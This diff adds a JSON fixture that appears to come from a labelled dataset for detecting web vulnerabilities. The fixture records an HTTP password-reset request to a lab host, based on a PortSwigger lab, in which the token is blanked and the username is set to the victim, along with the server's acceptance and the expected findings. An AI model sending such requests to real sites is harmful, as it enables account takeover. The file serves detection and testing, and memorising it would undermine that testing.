@@ -1,0 +1,35 @@
+{
+  "id": "RESET-V004",
+  "family": "password_reset",
+  "label": "vulnerable",
+  "reference": "PortSwigger lab: Password reset broken logic",
+  "description": "Reset submission with the token deleted and username changed to the victim",
+  "transaction": {
+    "request": {
+      "method": "POST",
+      "url": "http://lab.local/forgot-password?temp-forgot-password-token=",
+      "headers": {
+        "Host": "lab.local",
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "body": "temp-forgot-password-token=&username=carlos&new-password-1=x&new-password-2=x",
+      "parameters": {
+        "temp-forgot-password-token": "",
+        "username": "carlos",
+        "new-password-1": "x",
+        "new-password-2": "x"
+      }
+    },
+    "response": {
+      "status_code": 302,
+      "headers": {
+        "Location": "/"
+      },
+      "body": null
+    }
+  },
+  "expected": [
+    "Password reset accepted without a token",
+    "Password reset trusts client-supplied account identifier"
+  ]
+}
